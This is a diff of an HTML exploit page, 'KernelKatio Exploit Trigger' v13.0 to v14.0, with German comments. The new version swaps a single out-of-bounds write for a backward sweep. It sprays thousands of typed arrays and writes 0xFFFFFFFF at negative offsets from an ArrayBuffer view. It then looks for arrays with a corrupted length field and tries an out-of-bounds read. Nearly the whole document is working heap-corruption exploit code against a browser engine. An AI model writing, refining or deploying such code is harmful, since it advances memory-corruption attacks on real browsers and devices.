@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio Exploit Trigger v13.0 (Length Hijack)</title>
+    <title>KernelKatio Exploit Trigger v14.0 (Header Sweep)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -14,7 +14,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v13.0</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v14.0</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
     <div id="credits">❤️ Built by <span>KernelKatio</span> | Special thanks to <span>Dr. Senior</span> & <span>BreadJS</span> ❤️</div>
@@ -35,70 +35,67 @@
         }
 
         function init() {
-            // Wir testen nur noch mit 256 Bytes (64 Uint32 Elemente)
-            // Diese Größe wird von jemalloc dicht gepackt.
-            const SMALL_SIZE = 256;
-            const NUM_ELEMENTS = SMALL_SIZE / 4; // 64
-            
-            statusEl.textContent = `Status: Length Hijack - Small Allocations (256 bytes)`;
-            uiLog(`--- LENGTH HIJACK v13.0 (Small Allocations) ---`);
+            statusEl.textContent = `Status: Header Sweep v14.0 (256 byte chunks)`;
+            uiLog(`--- BACKWARD HEADER SWEEP v14.0 ---`);
 
             try {
-                // 1. Spray: Viele kleine Uint32Arrays
+                // 1. Spray: Viele kleine Arrays (256 Bytes = 64 Uint32 Elemente)
                 let victims = [];
                 for (let i = 0; i < 5000; i++) {
-                    victims.push(new Uint32Array(NUM_ELEMENTS)); 
+                    victims.push(new Uint32Array(64)); 
                 }
-                uiLog(`Phase 1: Sprayed 5000 Uint32Arrays of size ${SMALL_SIZE}.`);
+                uiLog(`Phase 1: Sprayed 5000 Uint32Arrays of 256 bytes.`);
 
-                // 2. Der verwundbare Buffer (gleiche Größe, um im gleichen Run zu landen)
-                let vulnBuffer = new ArrayBuffer(SMALL_SIZE);
+                // 2. Der verwundbare Buffer
+                let vulnBuffer = new ArrayBuffer(256);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Triggering Integer Overflow at -4 bytes...");
+                uiLog("Phase 2: Sweeping backwards to hit headers...");
 
-                // 3. Der Integer Overflow: Schreibt 0xFFFFFFFF an DataPtr - 4
-                let hugeIndex = 0xFFFFFFFF; 
-                try {
-                    vulnView32[hugeIndex] = 0xFFFFFFFF; 
-                    uiLog("Write executed at index 0xFFFFFFFF (-4 bytes).", true);
-                } catch (e) {
-                    uiLog(`Write failed: ${e.message}`, true);
-                }
-
-                uiLog("Phase 3: Scanning for corrupted lengths...");
-
-                // 4. Check: Hat eines der 5000 Arrays seine Länge geändert?
                 let corrupted = false;
-                for (let i = 0; i < victims.length; i++) {
-                    let len = victims[i].length;
+
+                // 3. Sweep: Wir schreiben rückwärts bis zu 8 KB (-2048 Elemente)
+                for (let offset = 1; offset <= 2048; offset++) {
+                    let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     
-                    // Wenn die Länge nicht mehr 64 ist, haben wir getroffen!
-                    if (len !== NUM_ELEMENTS) {
-                        uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                        uiLog(`Array ${i} length is now: ${len} (was ${NUM_ELEMENTS})`, true);
-                        
-                        // Wenn wir die Länge überschrieben haben, testen wir den OOB Read
-                        uiLog("Attempting OOB Read...", true);
-                        try {
-                            let oobRead = victims[i][0x1000]; // Lese weit außerhalb
-                            uiLog(`OOB Read succeeded! Value: 0x${oobRead.toString(16)}`, true);
-                        } catch (e) {
-                            uiLog(`OOB Read threw: ${e.message}`, true);
-                        }
-                        corrupted = true;
+                    try {
+                        // Wir schreiben 0xFFFFFFFF an die aktuelle Position
+                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
+                    } catch (e) {
                         break;
                     }
+
+                    // 4. Check: Haben wir einen Header getroffen? (Alle 4 Schritte prüfen)
+                    if (offset % 4 === 0) {
+                        for (let i = 0; i < victims.length; i++) {
+                            if (victims[i].length !== 64) {
+                                uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
+                                uiLog(`Hit at offset -${offset * 4} bytes.`, true);
+                                uiLog(`Array ${i} length is now: ${victims[i].length}`, true);
+                                
+                                // OOB Read triggern
+                                try {
+                                    let oob = victims[i][0x1000];
+                                    uiLog(`OOB Read succeeded! Value: 0x${oob.toString(16)}`, true);
+                                } catch (e) {
+                                    uiLog(`OOB Read threw: ${e.message}`, true);
+                                }
+                                corrupted = true;
+                                break;
+                            }
+                        }
+                    }
+                    if (corrupted) break;
                 }
 
                 if (!corrupted) {
-                    uiLog(`No corruption detected. The overflow missed the length field.`, true);
-                    statusEl.textContent = `Status: Failed to hit length.`;
+                    uiLog(`No corruption detected after sweeping 8 KB backwards.`, true);
+                    statusEl.textContent = `Status: Failed to hit header.`;
                 }
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
+                uiLog(`CRITICAL ERROR: ${errMsg}`, true);
                 statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
